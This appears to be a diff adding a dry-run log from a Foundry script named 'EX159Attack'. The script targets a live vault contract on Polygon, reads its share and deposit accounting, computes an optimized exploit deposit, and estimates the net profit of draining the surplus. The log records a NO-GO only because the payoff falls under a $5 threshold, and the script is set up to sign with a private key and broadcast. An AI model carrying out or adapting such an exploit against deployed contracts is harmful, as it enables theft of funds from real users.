@@ -1,0 +1,29 @@
+vault totalAssets=109815303118527421585 totalDeposit=3258822708961150279 shares=25336084807757960464619840 ratio_A/D=33.697845 A>2D=True
+EX-159 preflight
+  chain_id=137 latest_block=99627432 vault=0x8BA54959441124C315843057cA415DA0C815E161 codehash=0x42ddc99ca952606af7e494b0f2fe1033b15fb219f855f2a44bb126321046a23e
+  totalAssets=109815303118527421585 totalDeposit=3258822708961150279 shares=25336084807757960464619840 paused=false lockPeriod=0 lossyWrapper=0x0000000000000000000000000000000000000000
+  NO-GO: optimized max net 3.258496826690254143 POL; live POL price USD 0.056021175; on-chain net ~$0.176 (<$5); deposit must be EOA and withdraw in a later block.
+  OPTIMIZED_DEPOSIT_WEI=102808966677844410 (formula floor(D^2/(A-2D))); DESTROYED_DUST_LOSS bounded by fee 0.01%.
+Compiling 1 files with Solc 0.8.24
+Solc 0.8.24 finished in 132.71ms
+Compiler run successful!
+Traces:
+  [22158] EX159Attack::run()
+    ├─ [0] VM::envOr("DRY_RUN", 1) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envOr("OPERATION", "deposit") [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envOr("DEPOSIT_WEI", 102808966677844410 [1.028e17]) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envOr("PRIVATE_KEY", 0) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [6619] 0x8BA54959441124C315843057cA415DA0C815E161::vaultDeposit() [staticcall]
+    │   └─ ← [Return] 3258822708961150279 [3.258e18], 10000000000000000000000 [1e22], 25336084807757960464619840 [2.533e25]
+    ├─ [252] 0x8BA54959441124C315843057cA415DA0C815E161::totalAssets() [staticcall]
+    │   └─ ← [Return] 109815303118527421585 [1.098e20]
+    ├─ emit Plan(caller: 0x0000000000000000000000000000000000000000, chainId: 137, operation: "deposit", depositWei: 102808966677844410 [1.028e17], totalAssets: 109815303118527421585 [1.098e20], totalDeposit: 3258822708961150279 [3.258e18], sharesSupply: 25336084807757960464619840 [2.533e25], callerShares: 0, blockTimestamp: 1798146682 [1.798e9])
+    └─ ← [Stop]
+
+
+Script ran successfully.
+DRY-RUN complete. No transaction broadcast.
